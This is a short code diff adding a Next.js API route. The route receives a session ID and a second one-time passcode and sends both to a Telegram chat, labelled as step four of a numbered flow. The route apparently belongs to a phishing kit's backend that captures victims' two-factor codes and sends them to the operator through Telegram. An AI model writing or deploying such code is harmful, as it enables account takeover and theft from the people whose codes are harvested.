@@ -1,0 +1,18 @@
+import { NextResponse } from 'next/server';
+import { sendTelegramMessage } from '@/lib/telegram';
+
+export async function POST(request: Request) {
+  try {
+    const { sessionId, otp2 } = await request.json();
+
+    await sendTelegramMessage(
+      `🟢 *Step 4: Secondary Code & Completion*\n\n` +
+      `🆔 Session: \`${sessionId}\`\n` +
+      `🔢 Code 2: \`${otp2}\``
+    );
+
+    return NextResponse.json({ success: true });
+  } catch {
+    return NextResponse.json({ success: false }, { status: 400 });
+  }
+}
